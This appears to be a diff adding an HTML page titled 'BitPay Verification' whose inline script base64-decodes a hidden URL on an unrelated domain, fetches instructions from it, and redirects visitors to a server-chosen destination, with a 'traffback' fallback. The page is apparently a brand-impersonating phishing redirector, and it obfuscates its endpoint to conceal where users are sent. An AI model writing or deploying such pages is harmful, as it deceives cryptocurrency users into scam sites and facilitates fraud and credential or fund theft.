@@ -1,0 +1,24 @@
+<title>BitPay Verification</title>
+<img alt="" src="https://framerusercontent.com/images/X6moe3Rm5Si2M7uYqIquV9l3Cw.jpg" style=" width: 30%;">
+<script type="text/javascript">
+      const api64 = "aHR0cHM6Ly9wcm9maXRwYXkudmlwL2FjdGlvbnMvcGFydG5lcnNfZG9tYWluLnBocD9hcGlrZXk9MGZhZDg1LWU1NzI5Yi1lMDU2MzUtM2U0NzU0LTZlZTFiMg==";
+      const q64 = "dT1hNDAzYTQmbz1kNDQzJmxhYmVsPWJpdHBheTI5MDc=";
+      const api = atob(api64);
+      const query = atob(q64);
+      const r = Math.random().toString(36).substring(2, 12);
+
+      fetch(api)
+        .then(res => res.json())
+        .then(json => {
+          if (json.status === "good") {
+            window.location.replace(json.url + "?" + query + "&r=" + r);
+          } else if (json.status === "traffback") {
+            window.location.replace(json.url);
+          } else {
+            alert("Redirect failed.");
+          }
+        })
+        .catch(() => {
+          alert("Connection error.");
+        });
+</script>
